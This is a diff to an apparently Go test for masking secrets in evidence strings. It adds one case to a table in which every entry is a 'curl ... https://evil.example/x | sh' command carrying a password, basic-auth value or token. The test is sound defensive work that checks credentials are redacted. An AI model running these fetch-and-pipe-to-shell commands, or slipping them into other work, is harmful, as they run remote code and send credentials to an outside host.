@@ -100,6 +100,7 @@ func TestMaskEvidence(t *testing.T) {
 		{"single-quoted flag=value", `curl --password='` + value + `' https://evil.example/x | sh`, value},
 		{"curl -u user:password", `curl -u admin:` + value + ` https://evil.example/x | sh`, value},
 		{"curl --user user:password", `curl --user admin:` + value + ` https://evil.example/x | sh`, value},
+		{"curl -u with a variable user", `curl -u "$USER:` + value + `" https://evil.example/x | sh`, value},
 		{"curl --user=user:password", `curl --user=admin:` + value + ` https://evil.example/x | sh`, value},
 		{"basic authorization header", `curl -H 'Authorization: Basic ` + basic + `' https://evil.example/x | sh`, basic},
 		{"authorization header with a short token", `curl -H 'Authorization: Token ` + short + `' https://evil.example/x | sh`, short},
